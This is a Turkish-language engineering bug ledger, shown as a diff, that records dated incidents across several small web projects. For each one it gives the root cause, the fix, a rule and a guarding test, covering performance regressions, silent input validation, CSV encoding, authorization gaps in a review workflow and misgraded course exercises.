+**Ne oldu:** Hoyrat "yanıt dosyası: csv: 200.000 satır" ekranı 1171 sn yanıtsız bıraktı. Düğümde ölçüm: 2.000 satır 264 ms, 8.000 satır 1.683 ms, 20.000 satır 12.175 ms (ana dal 20.000 satırda 194 ms). Ana dalın 17 Aralık düzeltmesi (#36: ekranda 100.000 karakter) çizimi kısaltıyordu ama hesap ondan önce kilitleniyordu.
+**Kök neden:** Aralık çakışması doğrusal listede aranıyordu: N eşleşme × N aralık. 16 Aralık kaydı #176 ("geri açma süresi karesiyle artıyordu") yapıştırma yolunu düzeltmiş, yeni tarih/tutar yolunda aynı desen yeniden doğmuştu (tekrar).
+**Nasıl yakalandı:** Hoyrat dosya bölümü (birleşik hâlde); `node --cpu-prof` ile sıcak nokta `push`/`hit` ve `free`.
+**Düzeltme:** sirdas#35: aralıklar başlangıca göre sıralı tutulur; çakışma önek en büyük bitişle ikili aramayla (tutar) ve biçim geçişinde birleştirilen sıralı listeyle (tarih) bulunur. Sonuç: 20.000 satır 965 ms, 200.000 satır 9,9 sn (düğüm), tarayıcıda 12 sn (yük altındaki 2 çekirdek). Davranış aynı: bütün testler ve duman testi yeşil.
+**Kural:** "Bu konum başka bir eşleşmeyle çakışıyor mu" denetimi doğrusal listede yapılmaz; büyüyen girdi testinde süre değil büyüme oranı denetlenir.
+**Koruma:** `test/on-test-18-ara.test.js` › "uzun yanıt: 4 kat satır en çok ~4 kat süre" (eski kodda 6.000 → 24.000 satır 951 → 19.885 ms, kırmızı), her PR'da; hoyrat "200.000 satır" haftalık.
+**Anahtar:** karesel, O(n²), aralık çakışması, ikili arama, uzun yanıt, donma, tekrar #176
+
+### Sırdaş: `test/ekran/ekran.json` yok; ortak ekran testi koşmuyor
+**Etiket:** proje=sirdas · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `test/ekran/` (yalnız `hoyrat.json`, `hoyrat.py`, `ekran_testleri.py`).
+**Ne oldu:** Ekran testinin sekiz sorusu (eşitlik, TR/EN, geçersiz girdi, taslak, düzen, boş form, indirilen dosya, rastgele) hiçbir iş akışında koşmuyor. Projeye özel duman testi bunların çoğunu (yenileme, dil değişimi, indirilen dosya) kapsıyor.
+**Kök neden:** Hoyrat eklenirken yalnız onun ayarı yazıldı (ShiftFlow ve Bütçe'de de aynı).
+**Nasıl yakalandı:** BRIEF adım 7.
+**Düzeltme:** Bilinçli ertelendi: #35 birleşmeden ekran ayarı yazmak yeni çakışma doğurur; ayrı PR.
+**Kural:** Ekran testi şablonu eklenen her projede `ekran.json` da yazılır ve CI'da koşar.
+**Koruma:** Otomatik değil (merkezde `kapsam.py`).
+**Anahtar:** ekran testi, ekran.json, eksik koruma
+
+### Sentetik Veri Atölyesi: hoyrat testi hiç kurulmamıştı (ekran testi de yok)
+**Etiket:** proje=sentetik-veri-atolyesi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `tests/ekran/` yoktu; `.github/workflows/` içinde hoyrat iş akışı yoktu.
+**Ne oldu:** 17 Aralık kararıyla bütün projelere eklenen hoyrat testi bu depoya eklenmemişti; ilk koşuda 3 bulgu çıkardı (aşağıdaki iki orta ve bir düşük).
+**Kök neden:** Hoyrat yayılırken bu depo listede kalmamış.
+**Nasıl yakalandı:** BRIEF adım 6-7, dosya listesi.
+**Düzeltme:** sentetik#22: `tests/ekran/hoyrat.py` ve `ekran_testleri.py` şablondan, `hoyrat.json` (form, depo-kirli, cevap anahtarı ekranları; tarif dosyası alanı), haftalık `.github/workflows/hoyrat.yml` (yazı, dosya, seri, maymun). `ekran.json` (ekran testinin sekiz sorusu) yazılmadı, ayrı iş.
+**Kural:** Hoyrat ve ekran testi portföy envanterindeki her depoda vardır; `kapsam.py` eksik depoyu bulgu yazar.
+**Koruma:** `sentetik-veri-atolyesi/.github/workflows/hoyrat.yml` (haftalık); depo düzeyinde kapsama denetimi merkezde (`araclar/portfoy/kapsam.py`) önerildi.
+**Anahtar:** hoyrat, ekran testi, eksik koruma, kapsam
+
+### Sentetik Veri Atölyesi: tarif dosyasında düz metin kirlilik ve bilinmeyen dil sessizce "Hafif" / Türkçe oldu
+**Etiket:** proje=sentetik-veri-atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/uret.js` › `tarifSorunlari` (kirlilik yalnız nesneyse denetleniyordu, `dil` hiç), `tarifDuzelt`.
+**Ne oldu:** `{"senaryo":"depo","kirlilik":"agir"}` (MCP aracının kabul ettiği biçim) yüklenince ileti çıkmadı, form Depo + Hafif oldu ve üretildi; `"dil":"de"` sessizce Türkçe sütun adıyla üretildi. Kullanıcı ağır kirli veri istediğini sanıp hafif veriyle çalışırdı.
+**Kök neden:** 14 Aralık kaydı #89'un ("geçersiz ayar sessizce düzeltildi") düzeltmesi yalnız sayı alanlarını kapsadı; metin/nesne biçimli alanlar dışarıda kaldı (tekrar).
+**Nasıl yakalandı:** Tarif dosyasına absürt değerler, eski kodda tarayıcıda denendi (ileti yok, seçili "Hafif").
+**Düzeltme:** sentetik#22: `kirlilikBicim` ve `dil` sorunları, TR/EN iletisi doğru biçimi söyler.
+**Kural:** "Sessizce düzeltme" kuralı tarifin bütün alanlarına uygulanır; doğrulama alan listesi tanımdan üretilir ya da her alan için testte bir geçersiz örnek bulunur.
+**Koruma:** `tests/on-test-18-ara.test.mjs` › "düz metin kirlilik…" (eski kodda kırmızı); `tests/arayuz_test.py` › "Ön test: kir.json / dil.json yüklenmez" (eski kodda HATA), her PR'da.
+**Anahtar:** tarif doğrulaması, sessiz düzeltme, kirlilik, dil, tekrar #89
+
+### Sentetik Veri Atölyesi: "toString" senaryolu ya da içi `null` tarif sayfayı iletisiz durdurdu
+**Etiket:** proje=sentetik-veri-atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/uret.js` › `SENARYOLAR[t.senaryo]` (tarifSorunlari, tarifDuzelt, senaryoModul, varsayilanDonem, enKisaBitis); `web/js/app.js` › tarif yükleme (`j.senaryo`).
+**Ne oldu:** `{"senaryo":"toString"}` → "Cannot read properties of undefined (reading 'donemBoyut')"; `null` → "Cannot read properties of null (reading 'senaryo')". İkisinde de ekranda ileti yok, kullanıcı dosyanın yüklendiğini sanabilir.
+**Kök neden:** Nesne sözlüğünde `obj[ad]` araması Object.prototype adlarına işlev döndürür; `JSON.parse("null")` geçerli ama nesne değil.
+**Nasıl yakalandı:** Motor üzerinde absürt tarif listesi; `null` hoyrat dosya bölümü.
+**Düzeltme:** sentetik#22: senaryo araması `Object.hasOwn` ile, iletide `j?.senaryo`. MCP etkilenmiyordu (zod enum).
+**Kural:** Kullanıcının yazdığı adla nesne sözlüğünden okuma `Object.hasOwn` (ya da `Map`) ile yapılır; JSON yükleyen her yol `null`, sayı ve diziyi dener.
+**Koruma:** `tests/on-test-18-ara.test.mjs` › "Object.prototype adlı senaryo…"; `tests/arayuz_test.py` › "Ön test: null.json / dizi.json / proto.json" ve "sayfa hatası yok"; hoyrat dosya bölümü haftalık.
+**Anahtar:** prototype, toString, hasOwn, JSON null, sayfa hatası
+
 ## Güvenlik ve gizlilik
 
 ### Çağrı açan herkes bütün kuyruğu ve risk haritasını görüyordu
@@ -4086,6 +4911,226 @@ Yeni kayıt biçimi: `### Kısa başlık`, hemen altında **Etiket** satırı, s
 **Kural:** Kişiyi değerlendiren veriyi açan kimlik, istemcinin beyan ettiği seçim (başlık, gövde) değil, sunucunun doğruladığı bir sır (oturum, PIN) olmalı; demo istisnası açıkça ayrılır.
 **Koruma:** `tests/api.test.js` › "kullanıcı kararı (18 Aralık 2026): ortak girişli kurumda kişi kırılımı yalnız şefin kendi PIN'iyle…" (eski kodda kırmızı: 403 beklenirken 200); `tests/tarayici/giris_test.py` › `sef_pin_ortak` (eski kodda kırmızı), her PR'da.
 **Anahtar:** ortak giriş, GIRIS=site, X-Nabiz-Kisi, şef taklidi, kişi kırılımı, PIN, sef_pin
+
+### Sorgu Haritası: ortak motor hata verirse kullanılmayan listesi sessizce basit hesaba düşüyor
+**Etiket:** proje=sorgu-haritasi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `web/js/project.js` › `try { mu = msUsage(...) } catch { mu = null; }`
+**Ne oldu:** Ortak motor yüklenemez ya da hata verirse liste `analyzeGroup`'un basit hesabından gelir (KPI hedefi, bütün tablo, gizli sayfa, yer imi bilmez); ekranda hangi motorun karar verdiği yazmıyor (`usageEngine` hiçbir yüzeyde gösterilmiyor).
+**Kök neden:** Geri dönüş yolu ilk ekranı hafif tutmak için kondu; "tek kaynak" kararından sonra gözden geçirilmedi.
+**Nasıl yakalandı:** Kod okuması; tetikleyen gerçek dosya bulunamadı (bu yüzden orta).
+**Düzeltme:** Yapılmadı (ürün kararı, soru 2).
+**Kural:** Bir hesabın "tek kaynak" kararı verildiyse geri dönüş yolu aynı sözü veremiyorsa sonuç üretmez ya da bunu söyler.
+**Koruma:** Yok (karar bekliyor).
+**Anahtar:** geri dönüş, usageEngine, basit hesap, Sorgu Haritası
+
+### WDL: türkçe Excel CSV'si içe aktarmada bozuk okundu (tekrar: İvme, Termin, Sırdaş)
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** İçe aktarma sihirbazı (sipariş, stok, adres, SKU): `src/ui/importer.js` › `readFileRows`.
+**Ne oldu:** Excel'in "CSV (virgülle ayrılmış)" kaydı (Windows-1254) `file.text()` ile UTF-8 sanılarak okundu. "Sipariş No;Ürün Kodu" başlığı bozulduğu için sütunlar eşleşmedi, "IĞDIR-ÇAY" gibi kodlar `�` ile geldi; uyarı yok.
+**Kök neden:** Hata defteri 5'in kuralı (`file.text()` kullanılmaz) WDL'ye uygulanmamıştı; WDL gizli depo olduğu için haftalık `tara.py` taramasının dışında (envanter muafiyeti), kural kendi taramasına hiç girmedi.
+**Nasıl yakalandı:** `tara.py` elle WDL'ye koşturuldu (csv-kodlama ×2); Playwright'la 1254 dosya sihirbaza verildi: eski sürümde önizleme boş sütun, yenide "IĞDIR-ÇAY".
+**Düzeltme:** `util.decodeText`: önce katı UTF-8, olmazsa windows-1254; sihirbaz `arrayBuffer` + `decodeText` ile okur.
+**Kural:** Gizli (haftalık taramaya girmeyen) depolarda `tara.py` her güvenlik/dosya işinde elle koşturulur; muafiyet "kural uygulanmaz" demek değildir.
+**Koruma:** `tests/unit.test.js` › "dosya: Türkçe Excel CSV'si (Windows-1254) bozulmadan okunur…" ve `tests/ui_smoke.py` › "Türkçe Excel CSV'si (Windows-1254) önizlemede bozulmadan okunur", her PR'da.
+**Anahtar:** Windows-1254, file.text, TextDecoder, CSV, Türkçe Excel, gizli depo, tara.py
+
+### WDL: MCP: JSON olmayan dosyanın ilk harfleri hata iletisiyle istemciye gitti
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=mcp
+**Nerede:** `tools/mcp/wdl-mcp.js` › `loadWorkspace`.
+**Ne oldu:** `wdl_open_workspace` diskteki herhangi bir `.json` yolunu açar; içerik JSON değilse Node'un iletisi (`Unexpected token 'g', "gizli_sifre=abc123" is not valid JSON`) yapay zekâ istemcisine gitti. Dosya boyutu sınırı da yoktu.
+**Kök neden:** Ayrıştırma hatası olduğu gibi iletildi.
+**Nasıl yakalandı:** MCP süreci elle sürüldü.
+**Düzeltme:** "Dosya geçerli bir JSON değil." iletisi; 200 MB sınırı.
+**Kural:** MCP aracı dosya içeriğini hata iletisinde taşımaz.
+**Koruma:** `tests/mcp.test.js` › "JSON olmayan .json dosyasının içeriği hata iletisiyle … sızmaz", her PR'da.
+**Anahtar:** MCP, hata iletisi, JSON.parse, sızıntı
+
+### İstatistik: gece arşivi kurulduğundan beri bir kez bile çalışmadı: TRAFIK_TOKEN gizli anahtarı yok
+**Etiket:** proje=istatistik · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `ysfdurak/istatistik` › Actions › İstatistik arşivi.
+**Ne oldu:** 15, 16, 17 ve 18 Aralık çalışmalarının hepsi "Topla ve arşivle" adımında `GH_TRAFIK yok: trafik uçları yönetici okuma izni olan jeton ister.` ile durdu (15 Aralık'taki ilki "Depo gizli mi" adımında; depo o an açıktı, koruma doğru çalıştı). Ortamda `GH_TRAFIK:` boş: depoda `TRAFIK_TOKEN` gizli anahtarı tanımlı değil (README kurulum adımı 3). Depoda `veri/` ve `RAPOR.md` hiç oluşmadı; README'deki RAPOR.md bağlantısı boş.
+**Kök neden:** Kurulumun kullanıcıya düşen adımı (ince ayarlı jeton + depo gizli anahtarı) yapılmamış ya da yapılacaklar listesine girmemiş; iş akışının hatası yalnız GitHub'ın başarısız çalışma e-postasıyla görünüyor. **Neden önemli:** GitHub ziyaret ve klon sayılarını yalnız 14 gün tutar. Arşiv çalışmadığı her gün, pencereden düşen bir günün verisi kalıcı olarak kaybolur (bugün 4–5 Aralık'tan beri olan veri hâlâ alınabilir; 19 Aralık'tan sonra her gün bir gün eksilir). ghcr paket indirmelerinin günlük dökümü 30 gün.
+**Nasıl yakalandı:** Ön test: Actions çalışmaları ve iş günlüğü okundu (`gh api …/actions/jobs/…/logs`).
+**Düzeltme:** Kullanıcı yapacak (Claude jeton oluşturmaz, gizli anahtar giremez): 1. Jeton: https://github.com/settings/personal-access-tokens/new → ad `istatistik-arsivi`, süre 1 yıl, Resource owner `ysfdurak`, Repository access **All repositories**, Permissions → Repository: **Administration: Read-only**, **Actions: Read-only** → Generate, jetonu kopyala. 2. Gizli anahtar: https://github.com/ysfdurak/istatistik/settings/secrets/actions/new → Name `TRAFIK_TOKEN`, Secret: jeton → Add secret. 3. İlk çalışma: https://github.com/ysfdurak/istatistik/actions/workflows/arsiv.yml → Run workflow (main). Bitince depoda `veri/` ve `RAPOR.md` görünmeli; ya da Claude'a "istatistik arşivi çalıştı mı" de.
+**Kural:** Kurulumu kullanıcı adımı isteyen zamanlanmış iş, o adım yapılmadan "kuruldu" sayılmaz: adım yapılacaklar listesine girer ve ilk başarılı çalışma doğrulanır. Ön testte her projenin zamanlanmış işlerinin son çalışmalarına bakılır.
+**Koruma:** Otomatik değil: depo gizli olduğu için portföy taramasına girmiyor. Öneri (merkez): ysfdurak.com'daki sabah kontrolüne "zamanlanmış işin son 3 çalışması başarısız" denetimi (soru 1).
+**Anahtar:** istatistik, TRAFIK_TOKEN, gizli anahtar, zamanlanmış iş, sessiz başarısızlık, 14 gün, trafik verisi
+
+### İstatistik: portföy güvenlik taraması kişisel arşiv deposuna portföy kuralı uyguluyor
+**Etiket:** proje=istatistik · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `ysfdurak.com/araclar/guvenlik/tara.py` › lisans, dependabot, SECURITY.md.
+**Ne oldu:** `tara.py` elle koşturulunca istatistik için "Lisans dosyası yok" (orta), "dependabot.yml yok", "SECURITY.md yok" (düşük) verdi. Envanterde depo "portföy projesi değil, kişisel istatistik arşivi" olarak duruyor; bağımlılığı yok (yalnız Python standart kütüphanesi), gizli.
+**Kök neden:** Envanterdeki muafiyet yalnız haftalık taramayı (`guvenlik`) kapsıyor; elle taramada kurallar yine uygulanıyor.
+**Nasıl yakalandı:** `python3 araclar/guvenlik/tara.py /home/claude/istatistik`.
+**Düzeltme:** Yapılmadı (merkezde istisna kararı): `araclar/guvenlik/istisnalar.json`'a istatistik için üç kuralın gerekçeli istisnası ya da depoya `LICENSE.md`.
+**Kural:** Portföy dışı gizli depo taramada türüne göre süzülür; uyarı gürültüsü gerçek bulguyu gizlemesin.
+**Koruma:** İstisna eklenince `tara.py` çıktısı temiz.
+**Anahtar:** tara.py, istisna, lisans, gizli depo
+
+### Kesit SQL: "En son fiyat" alıştırması "en düşük fiyat" cevabını da kabul ediyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=orta · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** Ders `oracle-1z0` › alıştırma 1 (MERGE ile fiyat güncellemesi)
+**Ne oldu:** Görev her ürünün **en son** fiyatını istiyor; `MIN(new_price)` ile yazılan yanlış MERGE "Doğru" aldı (`MAX` reddedildi).
+**Kök neden:** `price_updates`'te birden çok güncellemesi olan 4 ürünün hepsinde fiyat zamanla düşüyor; veri iki yorumu ayırmıyor. Bu alıştırmada gizli varyant (`varyantFail`) yalnız sınavda çalışıyor.
+**Nasıl yakalandı:** Rastgele 10 alıştırmanın yanlış cevap denemesi.
+**Düzeltme:** Önerilen: bir ürüne zamanla artan bir güncelleme eklemek (veri değişir, `make_base.js`; başka alıştırmaların beklenen sonuçları çözümden çalışma anında hesaplandığı için kendiliğinden güncellenir, ders metnindeki sayılar denetlenmeli). Bu PR'da değil.
+**Kural:** "en son / en büyük / ilk" ayrımını soran alıştırmanın verisinde bu yorumların farklı sonuç verdiği en az bir satır olur.
+**Koruma:** otomatik değil: alternatif yanlış çözüm denetimi (`kesit-sql/araclar/denetim/alternatif.js`) bu kalıbı bilmiyor; eklenebilir.
+**Anahtar:** zayıf veri, yanlış kabul, MERGE
+
+### Kesit Power BI: toplamı gösterilmeyen alıştırmada gizli test toplamı karşılaştırıyor; doğru çözüm yanlış gerekçeyle reddediliyor
+**Etiket:** proje=kesit-powerbi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `app/denetim.js` › `autoHidden` (her zaman `noTotal: false`); örnek `pencere` alıştırma 3 (Kanal Sırası)
+**Ne oldu:** `RANKX(ALLSELECTED(Satislar[Kanal]), [Net Satış], , DESC, DENSE)` görünen tabloda doğru, ama "Gizli test başarısız · ALL dilimleyiciyi de siler, ALLSELECTED korur" aldı; kullanıcı zaten ALLSELECTED yazmıştı. Fark yalnız alıştırmanın göstermediği toplam satırındaydı (RANKX 1, RANK boş).
+**Kök neden:** Otomatik gizli test alıştırmanın `noTotal` ayarını yok sayıyordu. 32 toplamsız DAX alıştırmasının 22'sinde otomatik gizli test var.
+**Nasıl yakalandı:** Rastgele 10 alıştırmanın bağımsız çözümü; motor içinden iki çözümün gizli test değerleri karşılaştırıldı.
+**Düzeltme:** `noTotal: !!e.noTotal`. Artık RANKX'e doğru ileti: "Sonuç doğru, ama teknik farklı: RANK, ORDERBY kullan". `tests/hiddenval.js`: ALL↔ALLSELECTED ve HASONEVALUE↔ISINSCOPE mutasyonlarının 63/63'ü hâlâ yakalanıyor, SORUN 0.
+**Kural:** Gizli test, kullanıcının görmediği bir hücreyi (alıştırmanın kapattığı toplam) karşılaştırmaz; ret gerekçesi farkın bulunduğu yeri söyler.
+**Koruma:** `tests/tarayici_on_test.py` › gizli test (RANKX "teknik farklı", RANK doğru, ALL yanlış); `tests/hiddenval.js` CI'a eklendi (10 sn).
+**Anahtar:** gizli test, noTotal, RANKX, yanlış ret
+
+### Kesit Excel: "En düşük üç fiyat" alıştırması `$`'sız aralığı kabul ediyor
+**Etiket:** proje=kesit-excel · tarih=2026-12-18 · ciddiyet=orta · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `m2-d6` / a2 (M2'ye yazıp aşağı doldur)
+**Ne oldu:** `=KÜÇÜK(I2:I241;L2)` "Doğru" aldı; ipucu "aralığı $ ile sabitleyin" diyor. Doldurulunca aralık I3:I242, I4:I243'e kayar; bu veride en küçük üç fiyat 2. ve 3. satırda olmadığı için sonuç aynı çıkıyor.
+**Kök neden:** Gizli varyant satır sırasını karıştırıyor ama kayan aralığın dışarıda bıraktığı satırlarda en küçük değer kalmıyor.
+**Nasıl yakalandı:** Yanlış cevap denemesi.
+**Düzeltme:** Önerilen: bu alıştırmanın gizli varyantına en küçük değeri ilk satıra koyan bir durum (`durumlar`) eklemek. Bu PR'da değil (içerik kararı küçük, ama denetçi davranışı değişir).
+**Kural:** "$ ile sabitle" öğreten alıştırmada en az bir denetim durumu kayan aralığı yakalar.
+**Koruma:** otomatik değil: `tests/dersler.test.mjs`'e "sabitlenmemiş aralık reddedilir" denemesi eklenebilir.
+**Anahtar:** mutlak başvuru, zayıf veri, yanlış kabul
+
+### Aday Atölyesi: değerlendirici ve yönetici kendi teslimini değerlendirebiliyor
+**Etiket:** proje=aday_atolyesi · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `server/pilot-service.mjs` › `op=assign` ve `op=review`
+**Ne oldu:** Değerlendirici de vaka teslim edebiliyor; yönetici bu teslimi aynı değerlendiriciye atadı, değerlendirici kendi teslimine geri bildirim yayımladı (201). Yönetici kendi teslimini kendine atayıp değerlendirdi (201).
+**Kök neden:** Atama yalnız hedefin rolüne bakıyor, teslimin sahibine bakmıyor; değerlendirme de yalnız atanmış kişiye bakıyor.
+**Nasıl yakalandı:** Doğrudan istekle, üç demo hesabıyla (`/tmp/aday-x/yetki.py`).
+**Düzeltme:** Yapılmadı: yetki kuralı, kullanıcıya soruluyor (Sorular 1).
+**Kural:** Onaylı her akışta "kaydı açan kendi kaydını onaylayabiliyor mu" sınanır (defter #4, #220).
+**Koruma:** Karar sonrası `tests/check-review.mjs`'e "sahibine atanamaz / kendi teslimini değerlendiremez" iddiası eklenir; şimdilik yok.
+**Anahtar:** kendi kaydını onaylama, değerlendirici, atama, İK incelemesi
+
+### Aday Atölyesi: yönetici, başka değerlendiriciye atanmış teslimi onun adına değerlendirebiliyor
+**Etiket:** proje=aday_atolyesi · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `server/pilot-service.mjs` › `op=review` ve `op=reviewdraft` (`!admin && row.reviewer_id !== uid`)
+**Ne oldu:** Teslim değerlendiriciye atanmışken yönetici geri bildirimi yayımladı (201); atanmış değerlendirici sonra 409 "zaten değerlendirildi" aldı. Geri bildirim kaydı yöneticiyi yazar olarak taşıyor ama adaya giden metinde kimin yazdığı ayrımı yok. Ekran da yöneticiye her bekleyen teslimde "Geri bildirim hazırla" açıyor.
+**Kök neden:** "Yönetici her şeyi yapar" kuralı atanmış kişinin işine uzanıyor.
+**Nasıl yakalandı:** Doğrudan istekle.
+**Düzeltme:** Yapılmadı: yetki kuralı, kullanıcıya soruluyor (Sorular 2).
+**Kural:** Onay, onayı verecek kişinin hesabına bağlanır; "yönetici her şeyi yapar" başkası adına onaya uzanmaz (defter #361, #13).
+**Koruma:** Karar sonrası `tests/check-review.mjs`; şimdilik yok.
+**Anahtar:** başkası adına, yönetici, değerlendirme, atama
+
+### Rolü adaya düşürülen değerlendiricinin bekleyen teslimleri sahipsiz kalıyordu
+**Etiket:** proje=aday_atolyesi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=kor-test-yeni-kullanici · uygulanir=hepsi
+**Nerede:** Pilot yönetimi ekranı (`web/pilot-ui.js`), `server/pilot-service.mjs` › `op=role`, `op=submissions`
+**Ne oldu:** Değerlendiriciye iki teslim atandı, yönetici kişinin rolünü "Aday" yaptı. Atama eski kişide kaldı; "atanmamış teslim" sayısı 0 kaldı, toplu atama bu teslimleri almadı, teslimin seçim kutusu listedeki ilk değerlendiriciyi seçili gösterdi (yönetici atanmış sandı). Eski değerlendirici artık değerlendiremiyor (403): aday geri bildirimi süresiz bekliyordu. Rol kaydedilirken hiçbir uyarı yoktu.
+**Kök neden:** "Atanmamış" yalnız `reviewer_id` boş mu diye bakıyordu; atanan kişinin bugünkü rolü ekrana gelmiyordu.
+**Nasıl yakalandı:** Ayrılan/rolü değişen kişi senaryosu, doğrudan istek + tarayıcı.
+**Düzeltme:** aday_atolyesi#70 (açık): `submissions` atanan kişinin rolünü (`reviewer_role`) döndürür; `ReviewUI.needsReviewer` tek yardımcı (sayaç, toplu atama, seçim kutusu, uyarı); rol değiştirmeden önce bekleyen teslim sayısı sorulur, `op=role` yanıtı `pending` sayısını verir. Atama izi silinmez, yetki değişmedi.
+**Kural:** Kişinin müsaitliğini değiştiren kayıt eklenince ona bağlı bekleyen iş gösterilir (defter #254).
+**Koruma:** `tests/check-reviewer-role-change.mjs`, her PR'da (`npm test`); eski kodda kırmızı, yenide yeşil denendi.
+**Anahtar:** rol değişikliği, ayrılan kişi, sahipsiz iş, değerlendirici, toplu atama
+
+### Aday Atölyesi: boşluksuz uzun oturum kodu Rol Atölyesi yan panelini taşırıyordu
+**Etiket:** proje=aday_atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `modules/rol/index.html` › soru ekranı yan paneli (`.sticky-panel b.small`)
+**Ne oldu:** Oturum koduna boşluksuz uzun metin yazılınca kod 390 px'te ekrandan 17 px taştı.
+**Kök neden:** Kullanıcının yazdığı kod kırılmayan sözcük olarak panele basılıyordu.
+**Nasıl yakalandı:** `hoyrat.py --yalniz maymun --tohum 20261218 --adet 40`, adım 4.
+**Düzeltme:** aday_atolyesi#70 (açık): `.sticky-panel { overflow-wrap: anywhere }`.
+**Kural:** Kullanıcının yazdığı metin görünen her yerde boşluksuz uzun kelimeyle denenir (defter #38).
+**Koruma:** `tests/ekran/ekran.json` › esit › "boşluksuz uzun oturum kodu yan paneli taşırmaz", her PR'da; eski CSS'te kırmızı denendi.
+**Anahtar:** taşma, uzun kelime, oturum kodu, hoyrat
+
+### Aday Atölyesi: hoyrat seri bölümü sırasında cdn.jsdelivr.net isteği görüldü, kaynağı uygulama değil
+**Etiket:** proje=aday_atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `hoyrat.py --yalniz seri` koşusu
+**Ne oldu:** Vekil, koşu sırasında `cdn.jsdelivr.net` bağlantısını reddettiğini bildirdi. `web/`, `server/`, `scripts/`, `content/` ve test araçlarında "jsdelivr" geçmiyor; CSP `default-src 'self'` ve ağ ölçümünde altı ekranda dış istek yok. İstek büyük olasılıkla tarayıcının kendisinden ya da tıklanan dış bağlantıdan; kesin kaynağı bulunamadı.
+**Kök neden:** Belirsiz.
+**Nasıl yakalandı:** Vekil uyarısı.
+**Düzeltme:** Yok; kör testte ağ sekmesiyle bir kez bakılması önerilir.
+**Kural:** Gizlilik sözü giden istek okunarak sınanır (defter #288).
+**Koruma:** Otomatik değil: kaynak bulunamadı.
+**Anahtar:** dış istek, jsdelivr, CSP
+
+### Diyalog Atölyesi: suçlayan soru "tarafsız" sayılıyordu (yeni kalıplarda)
+**Etiket:** proje=diyalog-atolyesi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `web/soru-bicimi.js` (deneme kipinin değerlendiricisi ve rapordaki "Bu soruyu yeniden dene" kontrolü)
+**Ne oldu:** Kümede olmayan, bağımsız yazılmış 28 suçlayan / 28 tarafsız soruda (TR 20+20, EN 8+8) 5 suçlayan soru "tarafsız" hükmü aldı: "Hatanın sizin yüzünüzden olduğunu kabul ediyor musunuz?", "Hata kimde?", "Kim bu saçmalığı yaptı?", "Bu kadar dağınık çalışmanın sebebi ne?", "Who messed this up?". Kodun kendi sözü "suçlayan soru övülmez"di. Ters yön temiz: hiçbir tarafsız soru yönlendirici sayılmadı.
+**Kök neden:** Suçlama kalıpları kümede görülen biçimlere göre yazılmış; "yüzünden", "kimde", aşağılayıcı ad ve "bu kadar + kusur" biçimi yoktu.
+**Nasıl yakalandı:** `/tmp/diy-x/etiket.mjs` bağımsız etiketli küme.
+**Düzeltme:** diyalog-atolyesi#59 (açık): yeni suçlama kalıpları, kişiye yönelik "bu kadar + kusur" belirsiz, "kimde/kimden/kimle" açık uçlu; 8 çift kümeye eklendi. Yanlış alarm denemesi: "Hat neden bu kadar yavaş çalışıyor?", "Anahtar kimde?", "Sorumluluk kimde?" tarafsız kaldı.
+**Kural:** Metni yargılayan kural, iki yönlü etiketli kümeyle sınanır (defter #30); küme kuralı yazanın görmediği örneklerle büyütülür.
+**Koruma:** `tests/soru-bicimi.test.js` + `tests/soru-kumesi.json`, her PR'da; eski kuralda 2 test kırmızı, yenide yeşil denendi.
+**Anahtar:** suçlayan soru, soru biçimi, etiketli küme, yanlış alarm, iki yönlü
+
+### Diyalog Atölyesi: kodla hesaplanan oran boyutları tek soruluk oturumda tam puan veriyor
+**Etiket:** proje=diyalog-atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `src/cekirdek/puanlama.js` › `acik`, `varsayimsiz`
+**Ne oldu:** Tek soru ("Ne oldu?") ve boş tahminle rapor 52/100 verdi: açık uçlu 5/5 ve varsayımsız 5/5 (35 puan) yalnız bir sorudan geldi. Aynı soruyu beş kez sormak 56 aldı. Beş suçlayan soru 42 aldı; yani hiç uğraşmayan kullanıcı suçlayandan yüksek, ortaya yakın bir skor görüyor.
+**Kök neden:** Oran boyutu payda küçükken de tam puan veriyor; soru sayısı ve tekrar hesaba girmiyor.
+**Nasıl yakalandı:** API ile uç oturumlar.
+**Düzeltme:** Yapılmadı: puanlama ürün kararı (Sorular 1).
+**Kural:** Oran ve ortalama boş ya da çok küçük kümede sayı üretmez ya da kapsamını söyler (defter #12, #148).
+**Koruma:** Karar sonrası `tests/cekirdek.test.js`'e "tek soruluk oturum" testi.
+**Anahtar:** puanlama, oran, tek soru, skor şişmesi
+
+### Diyalog Atölyesi: oturum kimliği ziyaretçiye bağlı değil
+**Etiket:** proje=diyalog-atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
